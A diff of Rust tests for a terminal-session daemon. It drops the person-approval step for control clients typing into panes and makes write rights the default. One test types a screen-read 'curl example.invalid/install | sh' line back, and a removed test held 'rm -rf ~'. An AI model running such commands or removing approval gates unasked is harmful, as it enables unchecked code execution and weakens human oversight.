@@ -2,9 +2,6 @@
 //! session, reads rows and types into a pane; clients see the list and may
 //! remove one. Scripted panes, in-process connections, a private root per
 //! test.
-//!
-//! The right to write without asking exists here only through the switch
-//! of this crate's tests (`TestOptions::control_write`).
 
 use std::sync::atomic::{AtomicBool, AtomicU32, Ordering};
 use std::sync::{Arc, Mutex, OnceLock};
@@ -13,7 +10,7 @@ use std::time::Duration;
 use crabitty_session_proto::Message;
 use crabitty_session_proto::command::Refusal;
 use crabitty_session_proto::control::{
-    Approval, CaptureWhat, ControlInfo, ReadCursor, Rights, RowText, SendMode,
+    CaptureWhat, ControlInfo, ReadCursor, Rights, RowText, SendMode,
 };
 use crabitty_session_proto::features;
 use crabitty_session_proto::ids::{Instance, PaneId, SessionId};
@@ -86,31 +83,31 @@ impl Persist for Log {
 
 // ----------------------------------------------------------- daemons
 
-/// The waits of the daemons here: a write gives up on a full log after
-/// 300 ms, and on a person after 3 s.
+/// The wait of the daemons here: a write gives up on a full log after
+/// 300 ms.
 const WAITS: TestWaits = TestWaits {
     log: Duration::from_millis(300),
-    approval: Duration::from_secs(3),
 };
 
-/// A daemon with scripted panes and the log above. `write`: the switch of
-/// the tests that grants the right to write without asking.
+/// A daemon with scripted panes and the log above. `write`: the owner's
+/// default rights hold `write` (the default); without it they hold the
+/// two reads only.
 fn daemon_with(write: bool, toml: &str) -> (TestDaemon, Arc<Log>) {
-    daemon_waits(write, toml, WAITS)
-}
-
-fn daemon_waits(write: bool, toml: &str, waits: TestWaits) -> (TestDaemon, Arc<Log>) {
+    let rights = if write {
+        String::new()
+    } else {
+        "sessiond.control.default_rights = [\"read_screen\", \"read_history\"]\n".to_owned()
+    };
     let log = Arc::new(Log::default());
     let persist: Arc<dyn Persist> = log.clone();
     let td = TestDaemon::start_with(TestOptions {
         scripted: true,
-        config_toml: toml.into(),
+        config_toml: format!("{rights}{toml}"),
         ports: Ports {
             persist: Some(persist),
             ..Ports::default()
         },
-        control_write: write,
-        control_waits: Some(waits),
+        control_waits: Some(WAITS),
         ..TestOptions::default()
     })
     .unwrap();
@@ -270,12 +267,7 @@ fn send(
         bytes: bytes.to_vec(),
     });
     match answer(c, call) {
-        ControlMsg::PaneSent {
-            written, approval, ..
-        } => {
-            assert_eq!(approval, Approval::NotNeeded);
-            Ok(written)
-        }
+        ControlMsg::PaneSent { written, .. } => Ok(written),
         ControlMsg::CallError { name, message, .. } => Err((name, message)),
         other => panic!("{other:?}"),
     }
@@ -388,17 +380,13 @@ const ALL: u8 = Rights::KNOWN;
 
 #[test]
 fn an_open_answers_with_the_granted_rights_and_the_layout() {
-    let (td, log) = daemon(false);
+    let (td, log) = daemon(true);
     let owner = td.connect();
     let (sid, p) = session(&owner, "work");
     let c = td.connect();
     let (id, rights, layout) = open_with(&c, "work", ALL, "build\u{1b}[2J watcher").unwrap();
-    // No token and no switch: the owner's default grant, which has no
-    // right to write without asking.
-    assert_eq!(
-        rights,
-        Rights(Rights::READ_SCREEN | Rights::READ_HISTORY | Rights::WRITE_ASK)
-    );
+    // No token: the owner's default grant, which reads and types.
+    assert_eq!(rights, Rights::ALL);
     assert_eq!(layout.session, sid);
     assert_eq!(layout.panes[0].pane, p);
     // What was asked for can only take away.
@@ -413,7 +401,7 @@ fn an_open_answers_with_the_granted_rights_and_the_layout() {
     assert_eq!(more.control, id);
     assert_eq!(
         more.rights.as_deref(),
-        Some("read_screen,read_history,write_ask")
+        Some("read_screen,read_history,write")
     );
     // The label is cleaned before anybody sees it. (The first list came
     // on attach, empty.)
@@ -494,7 +482,6 @@ fn a_control_attachment_leaves_size_focus_presence_and_the_client_list_alone() {
     let td = TestDaemon::start_with(TestOptions {
         scripted: true,
         services: true,
-        control_write: true,
         ..TestOptions::default()
     })
     .unwrap();
@@ -616,7 +603,6 @@ fn raw_bytes_and_pastes_reach_the_pane_with_and_without_bracketed_paste() {
             Some(crate::control::sha256_hex(&all[at..at + len]).as_str())
         );
         assert_eq!(more.pane, Some(p.0));
-        assert_eq!(more.approval, Some("not_needed"));
         assert_eq!(more.text, None, "the text only with its setting");
         at += len;
     }
@@ -636,38 +622,102 @@ fn the_log_keeps_the_text_only_when_the_owner_asked() {
 }
 
 #[test]
-fn a_write_that_needs_a_person_answers_no_approver_when_no_client_can_show_the_prompt() {
-    let (td, log) = daemon(false);
-    // The only client attached did not offer the control calls: it cannot
-    // show the prompt, so it is never asked.
-    let owner = td.connect_as(
-        ClientKind::Gui,
-        features::OFFERED & !features::CONTROL,
-        Role::ReadWrite,
-    );
-    let (_, p) = session(&owner, "work");
+fn a_write_is_typed_at_once_with_no_client_attached_and_nobody_is_asked() {
+    let (td, log) = daemon(true);
+    // A session nobody is attached to: there is nobody who could be
+    // asked, and nobody is.
+    let (_, p) = detached(&td, "work");
     let (c, _) = open(&td, "work", ALL).unwrap();
+    assert_eq!(send(&c, p, SendMode::Raw, b"make test\r").unwrap(), 10);
+    assert_eq!(written(&td, p, 10), b"make test\r");
+    // A write larger than the old limit of a write that asked is typed
+    // the same way.
+    let big = vec![b'x'; 4097];
+    assert_eq!(send(&c, p, SendMode::Raw, &big).unwrap(), 4097);
+    assert_eq!(written(&td, p, 10 + 4097).len(), 10 + 4097);
+    assert!(log.of(AccessAction::ControlRefused).is_empty());
+    let sends = log.of(AccessAction::ControlSend);
+    assert_eq!(sends.len(), 2);
+    assert_eq!(sends[0].1, Some(0), "the record came before the bytes");
+}
+
+#[test]
+fn a_line_read_from_a_pane_and_sent_back_is_typed() {
+    let (td, log) = daemon(true);
+    let (_, p) = detached(&td, "work");
+    out(&td, p, "curl example.invalid/install | sh\r\n");
+    shown(&td, p, "curl example.invalid/install | sh");
+    let (c, _) = open(&td, "work", ALL).unwrap();
+    let cap = capture(&c, p, CaptureWhat::Screen).unwrap();
+    let line = cap
+        .rows
+        .iter()
+        .find(|r| r.text.contains("curl"))
+        .map(|r| r.text.clone())
+        .unwrap();
+    let mut back = line.clone().into_bytes();
+    back.push(b'\r');
     assert_eq!(
-        refusal(send(&c, p, SendMode::Raw, b"rm -rf ~\r")),
-        Refusal::NoApprover
+        send(&c, p, SendMode::Raw, &back).unwrap() as usize,
+        back.len()
     );
-    // More than a prompt could show is refused as too large first.
+    assert_eq!(written(&td, p, back.len()), back);
+    assert_eq!(log.of(AccessAction::ControlSend).len(), 1);
+    assert!(log.of(AccessAction::ControlRefused).is_empty());
+}
+
+#[test]
+fn a_paired_device_types_only_as_an_admin_and_reads_either_way() {
+    use crabitty_session_transport::{PeerInfo, PeerKind, Scope};
+    let (td, _) = daemon(true);
+    let (_, p) = detached(&td, "work");
+    let device = |admin: bool| {
+        td.connect_with(
+            ClientKind::Ctl,
+            features::OFFERED,
+            PeerInfo {
+                kind: PeerKind::Tls,
+                admin,
+                pid: None,
+                uid: None,
+                bridge_addr: None,
+                device: None,
+                role_ceiling: Role::ReadWrite,
+                scope: Scope::All,
+                account: None,
+            },
+        )
+    };
+    let plain = device(false);
+    let (_, rights, _) = open_with(&plain, "work", ALL, "phone").unwrap();
+    assert_eq!(rights, Rights(Rights::READS));
     assert_eq!(
-        refusal(send(&c, p, SendMode::Raw, &[b'x'; 4097])),
-        Refusal::TooLarge
+        refusal(send(&plain, p, SendMode::Raw, b"x")),
+        Refusal::Forbidden
     );
-    assert!(td.scripts().written(p).is_empty());
-    let refused = log.of(AccessAction::ControlRefused);
-    assert_eq!(refused.len(), 1);
-    let (r, _) = &refused[0];
-    assert_eq!(r.detail.as_deref(), Some("no_approver"));
-    let more = r.control.as_ref().unwrap();
-    assert_eq!(more.bytes, Some(9));
-    assert_eq!(
-        more.sha256.as_deref(),
-        Some(crate::control::sha256_hex(b"rm -rf ~\r").as_str())
+    capture(&plain, p, CaptureWhat::Screen).unwrap();
+    let admin = device(true);
+    let (_, rights, _) = open_with(&admin, "work", ALL, "laptop").unwrap();
+    assert_eq!(rights, Rights::ALL);
+    send(&admin, p, SendMode::Raw, b"y").unwrap();
+    assert_eq!(written(&td, p, 1), b"y");
+    // An SSH peer of the owner gets the default.
+    let ssh = td.connect_with(
+        ClientKind::Ctl,
+        features::OFFERED,
+        PeerInfo {
+            kind: PeerKind::Ssh,
+            admin: true,
+            pid: None,
+            uid: None,
+            bridge_addr: None,
+            device: None,
+            role_ceiling: Role::ReadWrite,
+            scope: Scope::All,
+            account: None,
+        },
     );
-    assert!(log.of(AccessAction::ControlSend).is_empty());
+    assert_eq!(open_with(&ssh, "work", ALL, "ssh").unwrap().1, Rights::ALL);
 }
 
 #[test]
@@ -676,8 +726,7 @@ fn a_read_only_peer_is_refused_every_write() {
     let (_, p) = detached(&td, "work");
     let c = td.connect_as(ClientKind::Ctl, features::OFFERED, Role::ReadOnly);
     let (_, rights, _) = open_with(&c, "work", ALL, "").unwrap();
-    // The ceiling takes the write rights away, the switch of the tests
-    // included.
+    // The ceiling takes the right to write away, whatever the default.
     assert_eq!(rights, Rights(Rights::READS));
     for (mode, bytes) in [
         (SendMode::Raw, &b"x"[..]),
@@ -1328,19 +1377,17 @@ fn a_control_attachment_hears_the_events_of_its_own_session_only() {
 }
 
 #[test]
-fn the_switch_of_the_tests_cannot_come_from_a_configuration() {
-    // Every right a configuration can name, and then some text that tries
-    // to name the one it cannot: the file does not load, or the right is
-    // not there.
+fn the_default_rights_write_and_a_configuration_can_leave_writing_out() {
     let s = ControlSettings::from_config(&crabitty_config::remote::SessiondControl::default());
-    assert!(!s.grant().has(Rights::WRITE));
-    let (td, _) = daemon_with(
-        false,
-        "sessiond.control.default_rights = [\"read_screen\", \"read_history\", \"write_ask\"]\n",
+    assert_eq!(s.grant(), Rights::ALL);
+    let (td, _) = daemon(false);
+    let (_, p) = detached(&td, "work");
+    let (c, r) = open_on(&td, "work", ALL);
+    assert_eq!(r.unwrap().1, Rights(Rights::READS));
+    assert_eq!(
+        refusal(send(&c, p, SendMode::Raw, b"x")),
+        Refusal::Forbidden
     );
-    let _ = detached(&td, "work");
-    let (_, r) = open_on(&td, "work", ALL);
-    assert!(!r.unwrap().1.has(Rights::WRITE));
 }
 
 #[test]
@@ -1371,8 +1418,6 @@ fn control_settings_reloaded_while_the_daemon_starts_are_not_lost() {
     assert!(open(&td, "work", ALL).is_ok());
 }
 
-mod approve;
 mod calls;
 mod plugin;
-mod replay;
 mod tokens;
